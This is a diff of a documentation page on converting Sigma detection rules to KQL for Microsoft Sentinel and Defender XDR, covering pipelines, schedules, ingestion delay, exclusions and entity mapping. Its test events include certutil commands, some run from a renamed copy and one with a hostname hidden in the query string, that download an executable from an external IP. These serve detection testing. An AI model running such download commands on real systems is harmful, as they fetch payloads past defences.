@@ -1,96 +1,47 @@
 ---
 icon: shield
-title: Sentinel vs Defender
-description: How Defender advanced hunting and Microsoft Sentinel differ for Sigma rules.
-badges: ["kusto", "microsoft_xdr", "sentinel_asim"]
+title: Microsoft Sentinel
+description: Pick the right Kusto pipeline for Sentinel, then schedule, tune and suppress the analytics rules it produces.
+badges: ["kusto", "sentinel_asim", "analytics rules"]
 ---
 
-Microsoft sells two products that both answer to KQL. [Defender XDR](/docs/defender) [advanced hunting](/docs/defender/hunting) queries the telemetry that Defender's own sensors collect. Microsoft Sentinel queries a Log Analytics workspace that holds whatever you connect to it. Both now live in the same Defender portal, so a hunter can open one query window and reach both.
+Microsoft Sentinel queries a Log Analytics workspace that holds whatever you connect to it, and [Defender XDR](/docs/defender) queries Defender's own telemetry. Both answer to KQL in the same portal, yet they differ in tables, retention, cost and schedule. A Sigma rule needs the right pipeline for its tables, then a schedule, exclusions and entity mappings that the Sigma file does not hold.
 
-That shared window hides real differences. The two stores use different tables and column names, keep data for different lengths of time, charge differently and run rules on different schedules. A Sigma rule has to be converted for the store it will run against, and the [Kusto backend](https://github.com/AttackIQ/pySigma-backend-kusto) ships three [pipelines](/docs/pipelines) for that job. This page compares the two stores and shows where each pipeline helps and where it breaks.
+> [!TIP] Do this
+> 1. Convert with `sigma convert -t kusto -p microsoft_xdr rules/` for Defender tables, `-p sentinel_asim` for mixed EDR data, and `-p azure_monitor` only for `service: security` rules.
+> 2. Set the lookup period equal to the frequency, and add an `ingestion_time()` filter for sources that arrive late.
+> 3. Keep permanent exclusions in Sigma filters, and use watchlists and automation rules only for lists that change often.
 
 ## Two data stores
 
-The table below sums up the differences that matter for detection work. The rest of the page explains each row.
-
 | | Defender XDR advanced hunting | Microsoft Sentinel |
 |---|---|---|
-| Data | Defender's own tables, such as `DeviceProcessEvents` and `IdentityLogonEvents` | Any connected source, such as `SecurityEvent`, `Event` (Sysmon), `Syslog` and `CommonSecurityLog`, plus Defender tables you stream in |
+| Data | Defender's own tables, such as `DeviceProcessEvents` | Any connected source, such as `SecurityEvent`, `Event` (Sysmon), `Syslog` and `CommonSecurityLog`, plus Defender tables you stream in |
 | Time column | `Timestamp` | `TimeGenerated` |
 | History | 30 days | 90 days in the analytics tier by default, up to 2 years, and up to 12 years in the data lake tier |
 | Cost | Included in the Defender licence | Charged per GB you ingest into the analytics tier |
 | Rule types | Custom detection rules, from continuous to every 24 hours | Scheduled rules (every 5 minutes to every 14 days) and NRT rules (every minute) |
 | Sigma pipeline | `microsoft_xdr` | `sentinel_asim` or `azure_monitor`, or `microsoft_xdr` for streamed Defender tables |
 
-The two portals are merging. Microsoft has said that Sentinel will leave the Azure portal after [31 March 2027](https://www.helpnetsecurity.com/2026/01/30/microsoft-transitioning-sentinel-to-defender-timeline/), after first setting July 2026. In the Defender portal, advanced hunting can query Sentinel tables next to Defender tables, and Microsoft now [recommends custom detections](https://learn.microsoft.com/en-us/azure/sentinel/compare-analytics-rules-custom-detections) as the rule type for new work. Analytics rules remain the tool for data that does not come from Defender, such as firewall, SaaS and custom logs.
-
-## Retention and history
-
-Advanced hunting keeps 30 days of Defender data. That is enough for most alerting and for a fresh hunt, but it is short for an investigation that starts months after the intrusion. Sentinel keeps workspace data for 90 days by default, and you can pay to keep it longer or move it to the cheaper [data lake tier](https://learn.microsoft.com/en-us/azure/sentinel/datalake/sentinel-lake-overview). Data in the lake tier is not available to analytics rules, so it serves investigations rather than detections.
+Sentinel leaves the Azure portal after [31 March 2027](https://www.helpnetsecurity.com/2026/01/30/microsoft-transitioning-sentinel-to-defender-timeline/). Microsoft now [recommends custom detections](https://learn.microsoft.com/en-us/azure/sentinel/compare-analytics-rules-custom-detections) for new work, and analytics rules remain the tool for firewall, SaaS and custom logs. The [data lake tier](https://learn.microsoft.com/en-us/azure/sentinel/datalake/sentinel-lake-overview) is cheap but not available to analytics rules. Every table you drop to save ingest cost is a set of rules you cannot run, so decide on detections before you trim data.
 
 > [!FIELD] Microsoft, 2021
-> In its deep dive on the Solorigate second stage, Microsoft concluded that a [protracted operation](https://www.microsoft.com/en-us/security/blog/2021/01/20/deep-dive-into-the-solorigate-second-stage-activation-from-sunburst-to-teardrop-and-raindrop/) like SolarWinds needs months of historical data to investigate. A 30-day hunting window would have held none of the initial access. If you hunt in advanced hunting, stream the Defender tables you care about into a store that keeps them longer.
-
-## Cost and coverage
-
-Defender data costs nothing extra to query in advanced hunting, because the licence pays for it. Sentinel bills by the volume you ingest, and that pushes teams to drop noisy tables. Every table you drop is a set of rules you cannot run, so decide which detections you need before you trim the data.
-
-Streaming Defender tables into Sentinel is the common compromise. It lets Sentinel rules and long-term hunts use Defender's process data, at the cost of paying to ingest it. The [log plans](https://learn.microsoft.com/en-us/azure/sentinel/log-plans) page sets out which tier each table can use.
-
-> [!FIELD] Microsoft, 2023
-> Microsoft first heard of the Storm-0558 email intrusions when a customer [reported anomalous Exchange Online data access](https://www.microsoft.com/en-us/security/blog/2023/07/14/analysis-of-storm-0558-techniques-for-unauthorized-email-access/). In July 2023, after the investigation, Microsoft said it would give [detailed email access logs](https://www.microsoft.com/en-us/security/blog/2023/07/19/expanding-cloud-logging-to-give-customers-deeper-security-visibility/) to Audit Standard customers, which had only been part of Audit Premium. Licensing decides what you can detect long before a rule does.
-
-## One rule, three pipelines
-
-Each pipeline targets a different set of tables. `microsoft_xdr` writes queries for Defender's `Device*` tables. `sentinel_asim` writes queries for the [ASIM](https://github.com/Azure/Azure-Sentinel/tree/master/Parsers/ASimProcessEvent) parser functions such as `imProcessCreate`, which merge [Sysmon](/docs/sources), Windows Security events, Defender and other EDRs into one schema. `azure_monitor` writes queries for the `SecurityEvent` table.
-
-The rule below looks for certutil downloading a file from a command shell. Switch the target to compare the three queries.
-
-```sigma live targets="kusto@microsoft_xdr,kusto@sentinel_asim,kusto@azure_monitor" focus="6-12" [Certutil from cmd]
-title: Certutil download from cmd
-logsource:
-  product: windows
-  category: process_creation
-detection:
-  img:
-    Image|endswith: '\certutil.exe'
-  cli:
-    CommandLine|contains|windash: '-urlcache'
-  parent:
-    ParentImage|endswith: '\cmd.exe'
-  condition: img and cli and parent
-```
-```json events
-[
-  {"_expect": true, "_note": "download from cmd", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"},
-  {"_expect": false, "_note": "cert check", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -verify cert.cer", "ParentImage": "C:\\Windows\\System32\\cmd.exe"},
-  {"_expect": false, "_note": "PowerShell parent", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"}
-]
-```
-
-The three queries differ in more than column names. Defender records the parent in the same row as the child, in `InitiatingProcessFolderPath`. ASIM has two candidate columns for the parent, so the pipeline checks both `ParentProcessName` and `ActingProcessName`. The `SecurityEvent` query reads event 4688, which records the parent path in `ParentProcessName`.
-
-> [!WARNING] azure_monitor sends everything to SecurityEvent
-> The `azure_monitor` pipeline maps every Windows category, including file, registry and network events, to `SecurityEvent`. Sysmon data collected by the Azure Monitor Agent lands in the `Event` table, which is where the [ASIM Sysmon parser](https://github.com/Azure/Azure-Sentinel/blob/master/Parsers/ASimProcessEvent/Parsers/ASimProcessCreateMicrosoftSysmon.yaml) reads it. A Sysmon registry rule converted with `azure_monitor` runs without error and never matches.
+> Microsoft concluded that a [protracted operation](https://www.microsoft.com/en-us/security/blog/2021/01/20/deep-dive-into-the-solorigate-second-stage-activation-from-sunburst-to-teardrop-and-raindrop/) like SolarWinds needs months of history to investigate. A 30-day hunting window would have held none of the initial access. Stream the Defender tables you care about into a store that keeps them longer.
 
 ## Choosing a pipeline
 
-Microsoft's position is that Sentinel content should be source-agnostic, and ASIM is its tool for that. A rule written against `imProcessCreate` keeps working when you swap Sysmon for Defender, or add a third-party EDR that has an ASIM parser. That argument is strongest for teams with mixed endpoint fleets.
+The [Kusto backend](https://github.com/AttackIQ/pySigma-backend-kusto) ships three [pipelines](/docs/pipelines). `microsoft_xdr` targets Defender's `Device*` tables. `sentinel_asim` targets [ASIM](https://github.com/Azure/Azure-Sentinel/tree/master/Parsers/ASimProcessEvent) functions such as `imProcessCreate`, which merge Sysmon, Security events, Defender and other EDRs into one schema. `azure_monitor` targets `SecurityEvent`.
 
-The counter-argument is that ASIM normalises column names but not always their meaning, and the next section shows a case. Parser functions also do work at query time, so they cost more to run than a query on one table.
+Microsoft argues for ASIM because a rule keeps working when you swap sensors. The counter-argument is that ASIM normalises column names but not always their meaning, and parser functions cost more at query time. I would use `microsoft_xdr` wherever the data is Defender's, including streamed tables in Sentinel. Use `sentinel_asim` when several sensors feed process data, and test each parser you rely on. Keep `azure_monitor` for `service: security` rules.
 
-I would use `microsoft_xdr` wherever the data is Defender's, including in Sentinel when you stream the Defender tables. It has the richest columns and one dialect for both portals. Use `sentinel_asim` when Sentinel holds process data from several sensors, and test each parser you rely on. Keep `azure_monitor` for rules on the Windows Security log (`service: security`), which is the data it was built for.
-
-> [!FIELD] Microsoft Threat Intelligence, 2023
-> Microsoft's [Volt Typhoon report](https://www.microsoft.com/en-us/security/blog/2023/05/24/volt-typhoon-targets-us-critical-infrastructure-with-living-off-the-land-techniques/) published its hunting queries twice. One set queries `DeviceProcessEvents` for Defender customers, and a separate set targets Sentinel. Even Microsoft maintains the two dialects side by side, which is the job a Sigma rule and two pipelines can do for you.
+> [!WARNING] azure_monitor sends everything to SecurityEvent
+> The pipeline maps every Windows category, including file, registry and network events, to `SecurityEvent`. Sysmon data from the Azure Monitor Agent lands in the `Event` table, where the [ASIM Sysmon parser](https://github.com/Azure/Azure-Sentinel/blob/master/Parsers/ASimProcessEvent/Parsers/ASimProcessCreateMicrosoftSysmon.yaml) reads it. A Sysmon registry rule converted with `azure_monitor` never matches.
 
 ## The missing column
 
-Original file names catch [renamed binaries](/docs/deeper/renamed), because the name in the file's version resource survives a rename. Defender stores it in `ProcessVersionInfoOriginalFileName`. Windows event 4688 has no such field, so `azure_monitor` cannot convert a rule that uses it.
+Original file names catch [renamed binaries](/docs/deeper/renamed). Defender stores the name in `ProcessVersionInfoOriginalFileName`, and event 4688 has no such field. ASIM has `TargetProcessFileOriginalName`, yet `sentinel_asim` maps `OriginalFileName` to `TargetProcessFilename` and then rejects it.
 
-ASIM should handle it, because its process schema has a `TargetProcessFileOriginalName` column. Yet the `sentinel_asim` pipeline maps `OriginalFileName` to `TargetProcessFilename`, and then rejects its own choice because that column is not in its schema list.
-
-Before reading on, try to make the rule below convert for `kusto@sentinel_asim` without losing the renamed copy. Deleting the `OriginalFileName` line makes it convert, but watch what happens to the events.
+Before reading on, try to make the rule below convert for `kusto@sentinel_asim` without losing the renamed copy. Deleting the `OriginalFileName` line makes it convert, but watch the events.
 
 ```sigma live targets="kusto@microsoft_xdr,kusto@sentinel_asim,kusto@azure_monitor" focus="6-8" [Exercise]
 title: Certutil download
@@ -107,13 +58,13 @@ detection:
 ```
 ```json events
 [
-  {"_expect": true, "_note": "certutil download", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe"},
-  {"_expect": true, "_note": "renamed copy", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.10/a.exe a.exe"},
-  {"_expect": false, "_note": "cert check", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -verify cert.cer"}
+  {"_expect": true, "_note": "An attacker downloads a payload from an external IP with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe"},
+  {"_expect": true, "_note": "An attacker downloads the same payload with a renamed copy of certutil", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.10/a.exe a.exe"},
+  {"_expect": false, "_note": "A user verifies a certificate file with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -verify cert.cer"}
 ]
 ```
 
-Removing the line costs you the renamed copy, and the events show it. The fix belongs in a pipeline instead. With [sigma-cli](https://github.com/SigmaHQ/sigma-cli), add a small pipeline whose priority is below the built-in one, so it renames the field before `sentinel_asim` checks it.
+The fix belongs in a pipeline. With [sigma-cli](https://github.com/SigmaHQ/sigma-cli), a pipeline with a lower priority renames the field before `sentinel_asim` checks it.
 
 ```yaml [pipelines/asim_original_file_name.yml]
 name: ASIM original file name
@@ -128,7 +79,7 @@ transformations:
 sigma convert -t kusto -p sentinel_asim -p pipelines/asim_original_file_name.yml rules/
 ```
 
-The editor on this page applies its own pipelines after the built-in ones, so the solution below uses the plain `kusto` target and a pipeline that does the whole ASIM mapping for this rule. It is short, and it shows how little a pipeline needs for one table.
+This editor applies page pipelines after built-in ones, so the solution uses the plain `kusto` target and a pipeline that does the whole ASIM mapping for this rule.
 
 ```sigma live targets="kusto" focus="6-8" [Solution]
 title: Certutil download
@@ -145,9 +96,9 @@ detection:
 ```
 ```json events
 [
-  {"_expect": true, "_note": "certutil download", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe"},
-  {"_expect": true, "_note": "renamed copy", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.10/a.exe a.exe"},
-  {"_expect": false, "_note": "cert check", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -verify cert.cer"}
+  {"_expect": true, "_note": "An attacker downloads a payload from an external IP with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe"},
+  {"_expect": true, "_note": "An attacker downloads the same payload with a renamed copy of certutil", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu.exe -urlcache -f http://203.0.113.10/a.exe a.exe"},
+  {"_expect": false, "_note": "A user verifies a certificate file with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil -verify cert.cer"}
 ]
 ```
 ```yaml pipeline target="kusto" focus="8"
@@ -169,11 +120,11 @@ postprocessing:
 ```
 
 > [!WARNING] Same column name, different meaning
-> Check the parsers before you trust the column. In the [Azure-Sentinel parsers](https://github.com/Azure/Azure-Sentinel/tree/master/Parsers/ASimProcessEvent/Parsers), only the Defender parser fills `TargetProcessFileOriginalName`. The Sysmon parser puts the original file name into `TargetProcessFilename`, while the Defender and Windows event parsers put the real file name there. On Sysmon data, the converted rule above still misses the renamed copy.
+> In the [Azure-Sentinel parsers](https://github.com/Azure/Azure-Sentinel/tree/master/Parsers/ASimProcessEvent/Parsers), only the Defender parser fills `TargetProcessFileOriginalName`. The Sysmon parser puts the original file name into `TargetProcessFilename`, so on Sysmon data the solution still misses the renamed copy.
 
 ## Known limits
 
-The Kusto backend has gaps that every target shares, and a few that belong to one pipeline. The table lists the ones found while writing this page, all reproduced with the backend version these docs use.
+Reproduced with the backend version these docs use:
 
 | Rule feature | `microsoft_xdr` | `sentinel_asim` | `azure_monitor` |
 |---|---|---|---|
@@ -182,8 +133,6 @@ The Kusto backend has gaps that every target shares, and a few that belong to on
 | `Computer` field | Error, no mapping | Error, maps to `DvcHostname`, then rejects it | Works |
 | IPv6 in `cidr` | Uses `ipv4_is_in_range` | Uses `ipv4_is_in_range` | Uses `ipv4_is_in_range` |
 | `Initiated` (Sysmon network) | Dropped without warning | Becomes `NetworkDirection =~ "true"` | Dropped without warning |
-
-The rule below shows the last two rows. It looks for outbound connections to a documentation range in IPv4 and IPv6.
 
 ```sigma live targets="kusto@microsoft_xdr,kusto@sentinel_asim,kusto@azure_monitor" focus="7-11" [Network limits]
 title: Outbound to a watched range
@@ -201,33 +150,205 @@ detection:
 ```
 ```json events
 [
-  {"_expect": true, "_note": "IPv4 outbound", "Initiated": "true", "DestinationIp": "203.0.113.25", "DestinationPort": 443},
-  {"_expect": true, "_note": "IPv6 outbound", "Initiated": "true", "DestinationIp": "2001:db8::25", "DestinationPort": 443},
-  {"_expect": false, "_note": "inbound", "Initiated": "false", "DestinationIp": "203.0.113.25", "DestinationPort": 443}
+  {"_expect": true, "_note": "A host opens an outbound HTTPS connection to an IPv4 address", "Initiated": "true", "DestinationIp": "203.0.113.25", "DestinationPort": 443},
+  {"_expect": true, "_note": "A host opens an outbound HTTPS connection to an IPv6 address", "Initiated": "true", "DestinationIp": "2001:db8::25", "DestinationPort": 443},
+  {"_expect": false, "_note": "A remote client connects inbound to this host on port 443", "Initiated": "false", "DestinationIp": "203.0.113.25", "DestinationPort": 443}
 ]
 ```
 
-The events match as expected, because they test the Sigma logic. The converted queries tell a different story. KQL's `ipv4_is_in_range` cannot parse an IPv6 address, so the IPv6 range in every query matches nothing. Hand-edit those lines to `ipv6_is_in_range` before you deploy.
+The events pass because they test the Sigma logic. In every query the IPv6 range matches nothing, so hand-edit it to `ipv6_is_in_range`. Defender and `SecurityEvent` lose the direction check and return inbound connections too. ASIM compares it with `"true"`, while the [ASIM Defender parser](https://github.com/Azure/Azure-Sentinel/blob/master/Parsers/ASimNetworkSession/Parsers/ASimNetworkSessionMicrosoft365Defender.yaml) only writes `Outbound`, `Inbound`, `Listen` or `Unknown`. For `Computer` on Defender, a sigma-cli pipeline with priority below 10 that maps it to `DeviceName` fixes the error.
 
-The direction check breaks in two ways. Defender and `SecurityEvent` lose it, so the queries also return inbound connections. ASIM keeps it but compares it with `"true"`, while the [ASIM Defender parser](https://github.com/Azure/Azure-Sentinel/blob/master/Parsers/ASimNetworkSession/Parsers/ASimNetworkSessionMicrosoft365Defender.yaml) only ever writes `Outbound`, `Inbound`, `Listen` or `Unknown`. That same parser shows the Defender equivalent: outbound rows have an `ActionType` of `ConnectionSuccess`, `ConnectionFailed` or `ConnectionRequest`.
+## Schedule and late events
 
-> [!TIP] Fix the host field in a pipeline
-> The `Computer` error has a one-line fix for Defender in sigma-cli. A pipeline that maps `Computer` to `DeviceName`, with a priority below 10, runs before `microsoft_xdr` and gives it a column it knows. The ASIM pipeline lists a placeholder called `Dvc fields` instead of real host columns, so no mapping gets a host field past it.
+A scheduled rule runs every 5 minutes to 14 days (the frequency) and reads up to 14 days of data (the period). Sentinel applies the period as the time range, so the converted query needs no time filter.
+
+| Frequency | Period | Result |
+|---|---|---|
+| 1 hour | 30 minutes | Half of every hour is never searched |
+| 1 hour | 1 hour | Complete, unless events arrive late |
+| 1 hour | 2 hours | Late events are caught, but most events alert twice |
+| 1 day | 8 days | A baseline, as in Microsoft's [Excessive Windows Logon Failures](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Windows%20Security%20Events/Analytic%20Rules/ExcessiveLogonFailures.yaml) |
+
+Sentinel delays each run by five minutes, and an event later than that falls behind its window. Read a wider window and alert only on rows that arrived since the last run, following Microsoft's [ingestion delay guide](https://learn.microsoft.com/en-us/azure/sentinel/ingestion-delay):
+
+```kusto [Hand-written: ingestion-time window]
+let ingestion_delay = 10m;
+let rule_look_back = 5m;
+SecurityEvent
+| where TimeGenerated >= ago(ingestion_delay + rule_look_back)
+| where ingestion_time() > ago(rule_look_back)
+| where EventID == 4625 and LogonType == 3
+```
+
+Pick `ingestion_delay` from measured data:
+
+```kusto [Hand-written: measure ingestion delay]
+SecurityEvent
+| where TimeGenerated > ago(1d)
+| extend delay = ingestion_time() - TimeGenerated
+| summarize p95 = percentile(delay, 95), worst = max(delay) by Computer
+| order by p95 desc
+```
+
+[NRT rules](https://learn.microsoft.com/en-us/azure/sentinel/near-real-time-rules) run every minute on rows ingested in the previous minute. A workspace allows 50, so save them for rules where minutes matter, such as a cleared Security log.
+
+## Filters or watchlists
+
+Before you schedule, run the converted query over 14 days and group by host, parent and command line. Each benign pattern you find becomes an exclusion. Detection-as-code teams keep exclusions in [Sigma filters](/docs/pipelines#filters-for-exclusions), reviewed and tested with the rule. SOC teams prefer [watchlists](https://learn.microsoft.com/en-us/azure/sentinel/watchlists-queries), which analysts edit in the portal.
+
+I keep structural exclusions, such as a build agent that fetches its CRL daily, in Sigma filters. I use watchlists for lists that change weekly and that other teams own, such as approved scanners. A pipeline adds the watchlist check to every converted query:
+
+```sigma live targets="kusto@azure_monitor" [Watchlist exclusion]
+title: Certutil download from cmd
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  img:
+    Image|endswith: '\certutil.exe'
+  cli:
+    CommandLine|contains|windash: '-urlcache'
+  parent:
+    ParentImage|endswith: '\cmd.exe'
+  condition: img and cli and parent
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker in a cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"},
+  {"_expect": false, "_note": "A user verifies a certificate file with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -verify cert.cer", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+]
+```
+```yaml pipeline focus="8"
+name: Watchlist allowlist
+priority: 100
+postprocessing:
+  - id: watchlist_allowlist
+    type: simple_template
+    template: |-
+      {query}
+      | where Computer !in (_GetWatchlist('CertutilAllowedHosts') | project SearchKey)
+```
+
+The watchlist check runs in Sentinel, so these test events cannot exercise it. Match on `SearchKey`, which Microsoft says performs best.
+
+## Narrow exclusions
+
+A loose exclusion is a bypass. The filter below silences a build agent that downloads a CRL from the internal PKI server. Before reading on, try to fix the filter so that the third event alerts again while the build agent stays quiet. The attacker added the PKI hostname to its own URL as a query string.
+
+```sigma live targets="kusto@azure_monitor,kusto@microsoft_xdr,kusto@sentinel_asim" [Exercise]
+title: Certutil download
+id: 6c2f0a51-3d7e-4b8a-9f61-2b4d8e7c1a90
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  img:
+    Image|endswith: '\certutil.exe'
+  cli:
+    CommandLine|contains|windash: '-urlcache'
+  condition: img and cli
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker in a cmd shell downloads a payload from an external IP", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"},
+  {"_expect": false, "_note": "The build agent fetches a certificate revocation list from the internal PKI", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://pki.contoso.com/crl/root.crl root.crl", "ParentImage": "C:\\BuildAgent\\bin\\Agent.Worker.exe"},
+  {"_expect": true, "_note": "An attacker hides the PKI hostname in the query string of a download", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe?x=pki.contoso.com a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+]
+```
+```yaml filter focus="8-9"
+title: Build agent CRL downloads
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 6c2f0a51-3d7e-4b8a-9f61-2b4d8e7c1a90
+  selection:
+    CommandLine|contains: 'pki.contoso.com'
+  condition: not selection
+```
+
+The filter matches the hostname anywhere. Tie the exclusion to the build agent as parent and to a URL that starts with the PKI server, so the attacker's command from `cmd.exe` alerts again.
+
+```sigma live targets="kusto@azure_monitor,kusto@microsoft_xdr,kusto@sentinel_asim" [Solution]
+title: Certutil download
+id: 6c2f0a51-3d7e-4b8a-9f61-2b4d8e7c1a90
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  img:
+    Image|endswith: '\certutil.exe'
+  cli:
+    CommandLine|contains|windash: '-urlcache'
+  condition: img and cli
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker in a cmd shell downloads a payload from an external IP", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"},
+  {"_expect": false, "_note": "The build agent fetches a certificate revocation list from the internal PKI", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://pki.contoso.com/crl/root.crl root.crl", "ParentImage": "C:\\BuildAgent\\bin\\Agent.Worker.exe"},
+  {"_expect": true, "_note": "An attacker hides the PKI hostname in the query string of a download", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.10/a.exe?x=pki.contoso.com a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+]
+```
+```yaml filter focus="8-10"
+title: Build agent CRL downloads
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 6c2f0a51-3d7e-4b8a-9f61-2b4d8e7c1a90
+  selection:
+    ParentImage|endswith: '\Agent.Worker.exe'
+    CommandLine|contains: ' http://pki.contoso.com/'
+  condition: not selection
+```
+
+The filter uses `ParentImage` and `CommandLine`, which every Kusto pipeline maps. A `Computer` filter would fail on two of them, as [known limits](#known-limits) shows.
+
+> [!FIELD] Microsoft, 2020
+> SUNBURST ran inside a [trusted, signed SolarWinds DLL](https://www.microsoft.com/en-us/security/blog/2020/12/18/analyzing-solorigate-the-compromised-dll-file-that-started-a-sophisticated-cyberattack-and-how-microsoft-defender-helps-protect/). An exclusion for "anything the monitoring server runs" would have hidden all of it. Exclude what a trusted tool does, not everything the tool does.
+
+## Incidents and automation
+
+| Setting | What I would do |
+|---|---|
+| [Automation rules](https://learn.microsoft.com/en-us/azure/sentinel/false-positives) | Use them for temporary noise such as a pentest, with an expiry date and a tag like `auto-closed: pentest-2026-q4`. Never for permanent exceptions, which belong in the rule's history. |
+| [Entity mapping](https://learn.microsoft.com/en-us/azure/sentinel/map-data-fields-to-entities) | Sigma has no entities. Map `Computer` and `Account` for `SecurityEvent`, or `DeviceName` and `AccountName` for Defender tables. |
+| Event grouping | One alert per run. One alert per row caps at 150 a run and buries the queue. |
+| Alert grouping | Group into incidents by the mapped host, so a rule firing on many hosts stands out. |
+
+```yaml [Hand-written: entity mappings in a rule template]
+entityMappings:
+  - entityType: Host
+    fieldMappings:
+      - identifier: FullName
+        columnName: Computer
+  - entityType: Account
+    fieldMappings:
+      - identifier: FullName
+        columnName: Account
+```
+
+Microsoft's 2,000+ templates in [Azure/Azure-Sentinel](https://github.com/Azure/Azure-Sentinel) show all these settings (`queryFrequency`, `queryPeriod`, `entityMappings`, `kind`). Read them for their settings even when you write the logic in Sigma.
 
 ## References
 
 - [pySigma Kusto backend](https://github.com/AttackIQ/pySigma-backend-kusto)
+- [Azure-Sentinel repository](https://github.com/Azure/Azure-Sentinel)
 - [Azure-Sentinel: ASIM process event parsers](https://github.com/Azure/Azure-Sentinel/tree/master/Parsers/ASimProcessEvent)
 - [Azure-Sentinel: ASIM network session parser for Defender](https://github.com/Azure/Azure-Sentinel/blob/master/Parsers/ASimNetworkSession/Parsers/ASimNetworkSessionMicrosoft365Defender.yaml)
+- [Azure-Sentinel: Excessive Windows Logon Failures template](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Windows%20Security%20Events/Analytic%20Rules/ExcessiveLogonFailures.yaml)
 - [Microsoft Learn: Compare analytics rules and custom detections](https://learn.microsoft.com/en-us/azure/sentinel/compare-analytics-rules-custom-detections)
-- [Microsoft Learn: Advanced hunting overview](https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-overview)
 - [Microsoft Learn: Log retention plans in Microsoft Sentinel](https://learn.microsoft.com/en-us/azure/sentinel/log-plans)
 - [Microsoft Learn: Microsoft Sentinel data lake](https://learn.microsoft.com/en-us/azure/sentinel/datalake/sentinel-lake-overview)
 - [Microsoft Learn: Scheduled analytics rules](https://learn.microsoft.com/en-us/azure/sentinel/scheduled-rules-overview)
 - [Microsoft Learn: Near-real-time rules](https://learn.microsoft.com/en-us/azure/sentinel/near-real-time-rules)
-- [Microsoft Learn: Microsoft Sentinel in the Defender portal](https://learn.microsoft.com/en-us/azure/sentinel/microsoft-sentinel-defender-portal)
+- [Microsoft Learn: Handle ingestion delay in scheduled analytics rules](https://learn.microsoft.com/en-us/azure/sentinel/ingestion-delay)
+- [Microsoft Learn: Build queries with watchlists](https://learn.microsoft.com/en-us/azure/sentinel/watchlists-queries)
+- [Microsoft Learn: Handle false positives](https://learn.microsoft.com/en-us/azure/sentinel/false-positives)
+- [Microsoft Learn: Map data fields to entities](https://learn.microsoft.com/en-us/azure/sentinel/map-data-fields-to-entities)
+- [Microsoft Learn: Service limits for Microsoft Sentinel](https://learn.microsoft.com/en-us/azure/sentinel/sentinel-service-limits)
 - [Help Net Security: New timeline for the Sentinel transition](https://www.helpnetsecurity.com/2026/01/30/microsoft-transitioning-sentinel-to-defender-timeline/)
-- [Microsoft: Volt Typhoon targets US critical infrastructure](https://www.microsoft.com/en-us/security/blog/2023/05/24/volt-typhoon-targets-us-critical-infrastructure-with-living-off-the-land-techniques/)
 - [Microsoft: Solorigate second-stage activation](https://www.microsoft.com/en-us/security/blog/2021/01/20/deep-dive-into-the-solorigate-second-stage-activation-from-sunburst-to-teardrop-and-raindrop/)
